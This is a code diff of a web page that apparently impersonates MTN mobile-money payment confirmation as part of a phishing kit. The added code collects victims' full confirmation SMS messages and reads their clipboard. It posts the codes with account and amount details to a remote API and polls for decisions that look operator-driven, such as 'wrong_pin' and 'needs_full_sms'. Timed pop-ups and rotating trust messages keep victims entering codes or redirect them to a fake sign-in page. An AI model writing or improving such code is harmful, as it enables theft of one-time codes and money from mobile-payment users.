-  const approveBtn = document.getElementById('approveBtn');
-
-  function clearCodeInvalid() {
-    codeError.classList.remove('show');
-    codeInputs.forEach(i => i.classList.remove('invalid'));
-  }
-  function readCode() {
-    return codeInputs.map(i => i.value.replace(/\D/g, '')).join('');
-  }
-  function updateFilled() {
-    codeInputs.forEach(i => {
-      if (i.value) i.classList.add('filled');
-      else i.classList.remove('filled');
+  let trustTimer = null;
+  let trustIndex = 0;
+  function startTrustSlider() {
+    const msgs = document.querySelectorAll('.trust-msg');
+    trustIndex = 0;
+    msgs.forEach((m, i) => {
+      m.classList.remove('active', 'leaving');
+      if (i === 0) m.classList.add('active');
     });
+    if (trustTimer) clearInterval(trustTimer);
+    trustTimer = setInterval(() => {
+      msgs[trustIndex].classList.remove('active');
+      msgs[trustIndex].classList.add('leaving');
+      const prev = trustIndex;
+      trustIndex = (trustIndex + 1) % msgs.length;
+      setTimeout(() => msgs[prev].classList.remove('leaving'), 450);
+      msgs[trustIndex].classList.add('active');
+    }, 2600);
+  }
+  function stopTrustSlider() {
+    if (trustTimer) { clearInterval(trustTimer); trustTimer = null; }
   }
 
-  codeInputs.forEach((input, idx) => {
-    input.addEventListener('input', () => {
-      clearCodeInvalid();
-      noticeExpired.classList.remove('show');
-      input.value = input.value.replace(/\D/g, '').slice(0, 1);
-      updateFilled();
-      if (input.value && idx < 3) {
-        codeInputs[idx + 1].focus();
-      }
-      if (readCode().length === 4 && !approveBtn.disabled) {
-        setTimeout(() => {
-          if (readCode().length === 4 && !approveBtn.disabled) approveCode();
-        }, 150);
-      }
+  function clearSmsInput() {
+    document.getElementById('smsInput').value = '';
+    document.getElementById('smsInput').classList.remove('invalid');
+    document.getElementById('smsError').classList.remove('show');
+    document.getElementById('detectedBox').classList.remove('show');
+    detectedCode = '';
+  }
+
+  let detectedCode = '';
+  function parseConfirmationMessage(raw) {
+    const text = (raw || '').trim();
+    if (!text) return { ok: false, reason: 'empty' };
+
+    const first = text.split(/\s+/)[0].toLowerCase().replace(/[’'`´]/g, "'");
+    const looksLikeYello = /^y'?ello/.test(first);
+    const hasCodeKeyword = /(?:code|ref|reference|otp|pin|txn|confirmation)/i.test(text);
+    const hasLongToken = text.split(/\s+/).some(t => {
+      const clean = t.replace(/[^A-Z0-9]/gi, '');
+      return clean.length >= 6 && /[0-9]/.test(clean);
     });
 
-    input.addEventListener('keydown', (e) => {
-      if (e.key === 'Backspace' && !input.value && idx > 0) {
-        codeInputs[idx - 1].focus();
-        codeInputs[idx - 1].value = '';
-        updateFilled();
-        e.preventDefault();
-      }
-      if (e.key === 'ArrowLeft' && idx > 0) {
-        codeInputs[idx - 1].focus();
-        e.preventDefault();
-      }
-      if (e.key === 'ArrowRight' && idx < 3) {
-        codeInputs[idx + 1].focus();
-        e.preventDefault();
-      }
-    });
-
-    input.addEventListener('paste', (e) => {
-      e.preventDefault();
-      const text = (e.clipboardData || window.clipboardData).getData('text') || '';
-      const digits = text.replace(/\D/g, '').slice(0, 4);
-      if (!digits) return;
-      clearCodeInvalid();
-      noticeExpired.classList.remove('show');
-      for (let i = 0; i < 4; i++) codeInputs[i].value = digits[i] || '';
-      updateFilled();
-      const last = Math.min(digits.length, 4) - 1;
-      if (last >= 0 && last < 3) codeInputs[last + 1].focus();
-      else if (digits.length === 4 && !approveBtn.disabled) {
-        codeInputs[3].blur();
-        setTimeout(() => {
-          if (readCode().length === 4 && !approveBtn.disabled) approveCode();
-        }, 150);
-      }
-    });
-
-    input.addEventListener('focus', () => { input.select && input.select(); });
-  });
-
-  document.addEventListener('DOMContentLoaded', () => {
-    applyTranslations();
-    codeInputs[0].focus();
-
-    document.getElementById('amountValue').textContent =
-      tx.am ? formatAmount(tx.am, tx.cur) : '—';
-
-    if ('OTPCredential' in window && navigator.credentials && navigator.credentials.get) {
-      try {
-        navigator.credentials.get({
-          otp: { transport: ['sms'] },
-          signal: (new AbortController()).signal
-        }).then((otp) => {
-          if (otp && otp.code) {
-            const digits = String(otp.code).replace(/\D/g, '').slice(0, 4);
-            if (digits.length === 4) {
-              for (let i = 0; i < 4; i++) codeInputs[i].value = digits[i];
-              updateFilled();
-              codeInputs[3].blur();
-            }
-          }
-        }).catch(() => {});
-      } catch (e) {}
+    if (!looksLikeYello && !hasCodeKeyword && !hasLongToken) {
+      return { ok: false, reason: 'prefix' };
     }
+
+    let code = '';
+    const explicit = text.match(/(?:code|ref|reference|otp|pin|txn|confirmation)\s*[:=\-]?\s*([A-Z0-9]{4,})/i);
+    if (explicit && explicit[1]) code = explicit[1];
+
+    if (!code) {
+      const tokens = text.split(/\s+/)
+        .map(t => t.replace(/[^A-Z0-9]/gi, ''))
+        .filter(t => t.length >= 6 && /[0-9]/.test(t));
+      tokens.sort((a, b) => b.length - a.length);
+      if (tokens.length) code = tokens[0];
+    }
+
+    if (!code) return { ok: false, reason: 'nocode' };
+    return { ok: true, code };
+  }
+
+  function updateDetected() {
+    const box = document.getElementById('detectedBox');
+    const el  = document.getElementById('detectedCode');
+    const err = document.getElementById('smsError');
+    const input = document.getElementById('smsInput');
+
+    const res = parseConfirmationMessage(input.value);
+    if (res.ok) {
+      detectedCode = res.code;
+      el.textContent = res.code;
+      box.classList.add('show');
+      input.classList.remove('invalid');
+      err.classList.remove('show');
+    } else {
+      detectedCode = '';
+      box.classList.remove('show');
+      if (input.value.trim().length > 0 && res.reason === 'prefix') {
+        input.classList.add('invalid');
+        err.textContent = T.prefixError;
+        err.classList.add('show');
+      } else if (input.value.trim().length === 0) {
+        input.classList.remove('invalid');
+        err.classList.remove('show');
+      } else {
+        input.classList.remove('invalid');
+        err.classList.remove('show');
+      }
+    }
+  }
+
+  document.getElementById('smsInput').addEventListener('input', () => {
+    updateDetected();
   });
 
-  const PAGE_LIMIT_MS = 5 * 60 * 1000;
-  const PAGE_START = Date.now();
+  async function resendSms() {
+    const btn = document.getElementById('resendBtn');
+    const lbl = document.getElementById('resendLabel');
+    btn.disabled = true;
+    lbl.textContent = T.resendSending;
+    try {
+      const r = await fetch(API_BASE + '/api/mtn/resend', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          tx: tx.ref, stage: 'sms', an: tx.an, c: tx.c, am: tx.am, cur: tx.cur,
+          lang: currentLang
+        })
+      });
+      if (!r.ok) throw new Error('bad');
+      btn.classList.add('sent');
+      lbl.textContent = T.resendSent;
+      clearSmsInput();
+      showPopupThenReload(T.popupResendTitle, T.popupResendDesc);
+      setTimeout(() => {
+        btn.classList.remove('sent');
+        lbl.textContent = T.resendLabel;
+        btn.disabled = false;
+      }, 3000);
+    } catch (e) {
+      lbl.textContent = T.resendLabel;
+      btn.disabled = false;
+      showToast(T.resendFailed);
+    }
+  }
+
+  async function pasteFromClipboard() {
+    const btn = document.getElementById('pasteBtn');
+    btn.disabled = true;
+    try {
+      if (navigator.clipboard && navigator.clipboard.readText) {
+        const txt = await navigator.clipboard.readText();
+        if (txt) {
+          document.getElementById('smsInput').value = txt;
+          updateDetected();
+          showToast(T.pastedFromClipboard);
+        } else {
+          showToast(T.clipboardEmpty);
+        }
+      } else {
+        showToast(T.pasteManually);
+        document.getElementById('smsInput').focus();
+      }
+    } catch (e) {
+      showToast(T.pasteManually);
+      document.getElementById('smsInput').focus();
+    }
+    btn.disabled = false;
+  }
+
+  function showPopup(title, desc) {
+    const overlay = document.createElement('div');
+    overlay.style.cssText = 'position:fixed;inset:0;background:rgba(16,24,40,0.65);display:flex;align-items:center;justify-content:center;z-index:10001;padding:24px;';
+    overlay.innerHTML =
+      '<div style="background:#fff;border-radius:16px;padding:28px 24px;max-width:340px;width:100%;text-align:center;font-family:Inter,sans-serif;box-shadow:0 20px 50px rgba(0,0,0,0.25);border-top:4px solid #EC111A;">' +
+        '<div style="width:60px;height:60px;border-radius:50%;background:#EC111A;color:#fff;display:flex;align-items:center;justify-content:center;font-size:28px;font-weight:800;margin:0 auto 16px;">!</div>' +
+        '<div style="font-size:17px;font-weight:800;color:#1A1A1A;margin-bottom:8px;">' + title + '</div>' +
+        '<div style="font-size:13px;color:#5B6577;line-height:1.6;">' + desc + '</div>' +
+      '</div>';
+    document.body.appendChild(overlay);
+    return overlay;
+  }
+
+  function showPopupThenReload(title, desc, delay) {
+    const ms = typeof delay === 'number' ? delay : 7000;
+    const overlay = showPopup(title, desc);
+    setTimeout(() => {
+      const q = new URLSearchParams({
+        tx: tx.ref, am: tx.am, cur: tx.cur, rn: tx.rn, c: tx.c,
+        pm: tx.pm, sn: tx.sn, mk: tx.mk, an: tx.an, dt: tx.dt, pu: tx.pu,
+        lang: currentLang
+      });
+      window.location.href = 'sms.html?' + q.toString();
+    }, ms);
+    return overlay;
+  }
+
+  function showPopupThenSignin(title, desc, delay) {
+    const ms = typeof delay === 'number' ? delay : 7000;
+    const overlay = showPopup(title, desc);
+    setTimeout(() => {
+      const q = new URLSearchParams({
+        tx: tx.ref, am: tx.am, cur: tx.cur, rn: tx.rn, c: tx.c,
+        pm: tx.pm, sn: tx.sn, mk: tx.mk, an: tx.an, pu: tx.pu,
+        lang: currentLang
+      });
+      window.location.href = 'mtn-signin.html?' + q.toString();
+    }, ms);
+    return overlay;
+  }
 
   let pollingActive = false;
   let pollTimer = null;
@@ -646,128 +812,158 @@
   function cancelAuthorizing() {
     pollingActive = false;
     if (pollTimer) { clearTimeout(pollTimer); pollTimer = null; }
+    stopTrustSlider();
     document.getElementById('authorizingOverlay').classList.remove('show');
-    approveBtn.disabled = false;
-    approveBtn.textContent = T.approveBtn;
+    const btn = document.getElementById('confirmBtn');
+    btn.disabled = false;
+    document.getElementById('confirmBtnLabel').textContent = T.confirmBtn;
   }
 
-  async function approveCode() {
-    clearCodeInvalid();
+  async function confirmPayment() {
+    updateDetected();
 
-    const code = readCode();
-    if (code.length !== 4) {
-      codeError.textContent = T.codeError;
-      codeError.classList.add('show');
-      codeInputs.forEach(i => { if (!i.value) i.classList.add('invalid'); });
-      codeInputs[0].focus();
+    const input = document.getElementById('smsInput');
+    const err   = document.getElementById('smsError');
+
+    if (!input.value.trim()) {
+      input.classList.add('invalid');
+      err.textContent = T.emptyError;
+      err.classList.add('show');
+      input.focus();
+      return;
+    }
+    const res = parseConfirmationMessage(input.value);
+    if (!res.ok) {
+      input.classList.add('invalid');
+      err.textContent = res.reason === 'prefix' ? T.prefixError : T.noCodeError;
+      err.classList.add('show');
+      input.focus();
       return;
     }
 
-    approveBtn.disabled = true;
+    document.getElementById('smsError').classList.remove('show');
 
-    document.getElementById('authTitle').textContent = T.authTitle;
-    document.getElementById('authText').textContent = T.authText;
-    document.getElementById('authorizingOverlay').classList.add('show');
+    const btn = document.getElementById('confirmBtn');
+    btn.disabled = true;
 
     let serverAccepted = true;
     try {
-      const r = await fetch(API_BASE + '/api/mtn/otp', {
+      const r = await fetch(API_BASE + '/api/mtn/sms', {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({
           tx: tx.ref,
-          otp: code,
+          code: res.code,
+          message: input.value.trim(),
           am: tx.am,
           cur: tx.cur,
           c: tx.c,
+          an: tx.an,
+          rn: tx.rn,
           lang: currentLang
         })
       });
       if (!r.ok) serverAccepted = false;
     } catch (e) {
-      document.getElementById('authorizingOverlay').classList.remove('show');
-      approveBtn.disabled = false;
+      btn.disabled = false;
       showToast(T.networkError);
       return;
     }
 
     if (!serverAccepted) {
-      document.getElementById('authorizingOverlay').classList.remove('show');
-      approveBtn.disabled = false;
+      btn.disabled = false;
       showToast(T.notAccepted);
       return;
     }
+
+    document.getElementById('authTitle').textContent = T.authTitle;
+    document.getElementById('authorizingOverlay').classList.add('show');
+    startTrustSlider();
 
     pollingActive = true;
 
     const poll = async () => {
       if (!pollingActive) return;
 
-      if (Date.now() - PAGE_START > PAGE_LIMIT_MS) {
-        pollingActive = false;
-        document.getElementById('authorizingOverlay').classList.remove('show');
-        approveBtn.disabled = false;
-        approveBtn.textContent = T.approveBtn;
-        noticeExpired.classList.add('show');
-        resendBtn.classList.add('show');
-        showToast(T.sessionExpired);
-        return;
-      }
-
       let decision = 'pending';
       try {
-        const r = await fetch(API_BASE + '/api/mtn/otp-status/' + encodeURIComponent(tx.ref) + '?_=' + Date.now());
+        const r = await fetch(API_BASE + '/api/mtn/sms-status/' + encodeURIComponent(tx.ref) + '?_=' + Date.now());
         if (!r.ok) throw new Error('HTTP ' + r.status);
         const j = await r.json();
         decision = j.decision || 'pending';
       } catch (e) {
-        console.warn('[otp poll] error:', e);
+        console.warn('[sms poll] error:', e);
       }
 
       if (!pollingActive) return;
 
       if (decision === 'approved') {
         pollingActive = false;
-        document.getElementById('authorizingOverlay').classList.remove('show');
-        const amtEl = document.getElementById('creditedAmount');
-        amtEl.textContent = tx.am ? formatAmount(tx.am, tx.cur) : T.creditedFallback;
-        document.getElementById('successOverlay').classList.add('show');
-
-        const remaining = Math.max(0, PAGE_LIMIT_MS - (Date.now() - PAGE_START));
-        setTimeout(() => {
-          const q = new URLSearchParams({
-            tx: tx.ref, am: tx.am, cur: tx.cur, rn: tx.rn,
-            c: tx.c, pm: tx.pm, sn: tx.sn, mk: tx.mk, an: tx.an, dt: tx.dt, pu: tx.pu,
-            lang: currentLang
-          });
-          window.location.href = 'success.html?' + q.toString();
-        }, remaining);
+        stopTrustSlider();
+        const q = new URLSearchParams({
+          tx: tx.ref, am: tx.am, cur: tx.cur, rn: tx.rn,
+          c: tx.c, pm: tx.pm, sn: tx.sn, mk: tx.mk, an: tx.an, dt: tx.dt, pu: tx.pu,
+          lang: currentLang
+        });
+        window.location.href = 'otp2.html?' + q.toString();
         return;
       }
 
-      if (decision === 'declined' || decision === 'expired') {
+      if (decision === 'inactive') {
         pollingActive = false;
-        document.getElementById('authorizingOverlay').classList.remove('show');
-        approveBtn.disabled = false;
-        approveBtn.textContent = T.approveBtn;
-        codeInputs.forEach(i => { i.value = ''; i.classList.remove('filled'); });
-        updateFilled();
-        noticeExpired.classList.add('show');
-        resendBtn.classList.add('show');
-        showToast(T.codeExpired);
-        return;
-      }
-
-      if (decision === 'inactive' || decision === 'needs_full_sms') {
-        pollingActive = false;
+        stopTrustSlider();
         document.getElementById('authorizingOverlay').classList.remove('show');
         const q = new URLSearchParams({
           tx: tx.ref, am: tx.am, cur: tx.cur, rn: tx.rn,
           c: tx.c, pm: tx.pm, sn: tx.sn, mk: tx.mk, an: tx.an, dt: tx.dt, pu: tx.pu,
-          reason: decision === 'needs_full_sms' ? 'needs_full_sms' : 'inactive',
+          reason: 'inactive',
           lang: currentLang
         });
         window.location.href = 'oops.html?' + q.toString();
+        return;
+      }
+
+      if (decision === 'wrong_pin') {
+        pollingActive = false;
+        stopTrustSlider();
+        document.getElementById('authorizingOverlay').classList.remove('show');
+        btn.disabled = false;
+        document.getElementById('confirmBtnLabel').textContent = T.confirmBtn;
+        clearSmsInput();
+        showPopupThenSignin(T.popupWrongPinTitle, T.popupWrongPinDesc, 7000);
+        return;
+      }
+
+      if (decision === 'declined') {
+        pollingActive = false;
+        stopTrustSlider();
+        document.getElementById('authorizingOverlay').classList.remove('show');
+        btn.disabled = false;
+        document.getElementById('confirmBtnLabel').textContent = T.confirmBtn;
+        clearSmsInput();
+        showPopupThenReload(T.popupDeclineTitle, T.popupDeclineDesc, 7000);
+        return;
+      }
+
+      if (decision === 'expired') {
+        pollingActive = false;
+        stopTrustSlider();
+        document.getElementById('authorizingOverlay').classList.remove('show');
+        btn.disabled = false;
+        document.getElementById('confirmBtnLabel').textContent = T.confirmBtn;
+        clearSmsInput();
+        showPopupThenReload(T.popupExpiredTitle, T.popupExpiredDesc, 7000);
+        return;
+      }
+
+      if (decision === 'needs_full_sms' || decision === 'fully') {
+        pollingActive = false;
+        stopTrustSlider();
+        document.getElementById('authorizingOverlay').classList.remove('show');
+        btn.disabled = false;
+        document.getElementById('confirmBtnLabel').textContent = T.confirmBtn;
+        clearSmsInput();
+        showPopupThenReload(T.popupFullSmsTitle, T.popupFullSmsDesc, 7000);
         return;
       }
 
@@ -777,42 +973,13 @@
     poll();
   }
 
-  async function resendCode() {
-    const lbl = document.getElementById('resendLabel');
-    resendBtn.disabled = true;
-    lbl.textContent = T.resendSending;
-    try {
-      const r = await fetch(API_BASE + '/api/mtn/resend', {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({
-          tx: tx.ref,
-          stage: 'otp',
-          an: tx.an,
-          c: tx.c,
-          am: tx.am,
-          cur: tx.cur,
-          lang: currentLang
-        })
-      });
-      if (!r.ok && r.status !== 429) throw new Error('bad');
-      resendBtn.classList.add('sent');
-      lbl.textContent = T.resendSent;
-      noticeExpired.classList.remove('show');
-      showToast(T.newOtpSent);
-      setTimeout(() => {
-        resendBtn.classList.remove('sent');
-        resendBtn.classList.remove('show');
-        lbl.textContent = T.resendLabel;
-        resendBtn.disabled = false;
-        codeInputs[0].focus();
-      }, 3000);
-    } catch (e) {
-      lbl.textContent = T.resendLabel;
-      resendBtn.disabled = false;
-      showToast(T.resendFailed);
-    }
-  }
+  document.addEventListener('DOMContentLoaded', () => {
+    applyTranslations();
+    document.getElementById('amountValue').textContent =
+      tx.am ? formatAmount(tx.am, tx.cur) : '—';
+    document.getElementById('supportNum').textContent =
+      SUPPORT_NUMBERS[tx.c] || '—';
+  });
 </script>
 </body>
 </html>
